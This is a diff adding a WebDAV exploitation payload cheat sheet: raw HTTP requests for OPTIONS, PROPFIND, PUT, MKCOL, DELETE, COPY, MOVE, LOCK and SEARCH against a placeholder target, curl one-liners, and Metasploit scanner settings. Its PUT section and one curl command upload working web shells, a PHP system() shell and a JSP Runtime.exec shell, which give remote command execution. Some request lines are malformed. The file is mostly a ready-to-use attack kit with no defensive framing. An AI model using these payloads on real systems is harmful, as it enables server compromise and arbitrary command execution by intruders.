@@ -1,0 +1,193 @@
+WebDAV Exploitation Payloads
+=============================
+
+BASIC WEBDAV METHODS:
+---------------------
+OPTIONS / HTTP/1.1
+PROPFIND / HTTP/1.1
+PROPPATCH / HTTP/1.1
+MKCOL /test/ HTTP/1.1
+DELETE /test/ HTTP/1.1
+PUT /test.txt HTTP/1.1
+COPY /source.txt HTTP/1.1 /dest.txt HTTP/1.1
+MOVE /source.txt HTTP/1.1 /dest.txt HTTP/1.1
+LOCK /test.txt HTTP/1.1
+UNLOCK /test.txt HTTP/1.1
+
+PROPFIND REQUESTS:
+------------------
+PROPFIND / HTTP/1.1
+Host: target.com
+Depth: 0
+Content-Type: text/xml
+Content-Length: 200
+
+<?xml version="1.0" encoding="utf-8"?>
+<propfind xmlns="DAV:">
+<prop>
+<getcontentlength/>
+<getlastmodified/>
+<executable/>
+<resourcetype/>
+<checked-in/>
+<checked-out/>
+</prop>
+</propfind>
+
+PROPFIND / HTTP/1.1
+Host: target.com
+Depth: 1
+Content-Type: text/xml
+
+<?xml version="1.0"?>
+<d:propfind xmlns:d="DAV:">
+<d:prop>
+<d:displayname/>
+<d:getcontentlength/>
+<d:getlastmodified/>
+</d:prop>
+</d:propfind>
+
+PROPFIND / HTTP/1.1
+Host: target.com
+Depth: infinity
+Content-Type: text/xml
+
+<?xml version="1.0"?>
+<a:propfind xmlns:a="DAV:">
+<a:prop>
+<a:getcontentlength/>
+<a:getlastmodified/>
+<a:executable/>
+</a:prop>
+</a:propfind>
+
+PUT REQUESTS (File Upload):
+---------------------------
+PUT /shell.php HTTP/1.1
+Host: target.com
+Content-Type: application/x-httpd-php
+Content-Length: 30
+
+<?php system($_GET['cmd']); ?>
+
+PUT /shell.jsp HTTP/1.1
+Host: target.com
+Content-Type: text/html
+Content-Length: 200
+
+<%@ page import="java.io.*" %>
+<%
+String cmd = request.getParameter("cmd");
+Process p = Runtime.getRuntime().exec(cmd);
+BufferedReader br = new BufferedReader(new InputStreamReader(p.getInputStream()));
+String line;
+while((line = br.readLine()) != null) {
+    out.println(line);
+}
+%>
+
+PUT /test.txt HTTP/1.1
+Host: target.com
+Content-Type: text/plain
+Content-Length: 10
+
+test content
+
+MKCOL REQUESTS (Directory Creation):
+------------------------------------
+MKCOL /testdir/ HTTP/1.1
+Host: target.com
+
+MKCOL /uploads/ HTTP/1.1
+Host: target.com
+
+MKCOL /backup/ HTTP/1.1
+Host: target.com
+
+DELETE REQUESTS:
+----------------
+DELETE /test.txt HTTP/1.1
+Host: target.com
+
+DELETE /testdir/ HTTP/1.1
+Host: target.com
+
+COPY/MOVE REQUESTS:
+-------------------
+COPY /source.txt HTTP/1.1
+Destination: /dest.txt
+Host: target.com
+
+MOVE /source.txt HTTP/1.1
+Destination: /dest.txt
+Host: target.com
+
+LOCK/UNLOCK REQUESTS:
+---------------------
+LOCK /test.txt HTTP/1.1
+Host: target.com
+Timeout: Infinite
+Content-Type: text/xml
+Content-Length: 200
+
+<?xml version="1.0" encoding="utf-8"?>
+<D:lockinfo xmlns:D="DAV:">
+<D:lockscope><D:exclusive/></D:lockscope>
+<D:locktype><D:write/></D:locktype>
+<D:owner>
+<D:href>http://origin.com</D:href>
+</D:owner>
+</D:lockinfo>
+
+UNLOCK /test.txt HTTP/1.1
+Host: target.com
+Lock-Token: <opaquelocktoken:xxxxx>
+
+SEARCH REQUESTS:
+----------------
+SEARCH / HTTP/1.1
+Host: target.com
+Content-Type: text/xml
+Content-Length: 300
+
+<?xml version="1.0"?>
+<g:searchrequest xmlns:g="DAV:">
+<g:sql>
+SELECT "DAV:displayname", "DAV:getcontentlength"
+FROM SCOPE("hierarchical traversal of \"/\"")
+WHERE "DAV:ishidden" = False
+</g:sql>
+</g:searchrequest>
+
+CURL COMMANDS:
+--------------
+curl -X OPTIONS http://target.com/ -v
+curl -X PROPFIND http://target.com/ -H "Depth: 1" -H "Content-Type: text/xml" -d @propfind.xml
+curl -X PUT http://target.com/shell.php -d "<?php system(\$_GET['cmd']); ?>"
+curl -X MKCOL http://target.com/testdir/
+curl -X DELETE http://target.com/test.txt
+curl -X COPY http://target.com/source.txt -H "Destination: /dest.txt"
+curl -X MOVE http://target.com/source.txt -H "Destination: /dest.txt"
+
+METASPLOIT WEBDAV MODULE PAYLOADS:
+-----------------------------------
+For auxiliary/scanner/http/webdav_scanner:
+- Set RHOSTS to target IP
+- Set RPORT to target port (usually 80 or 443)
+- Set PATH to / or specific directory
+- Set METHOD to OPTIONS, PROPFIND, PUT, etc.
+
+
+
+
+
+
+
+
+
+
+
+
+
+
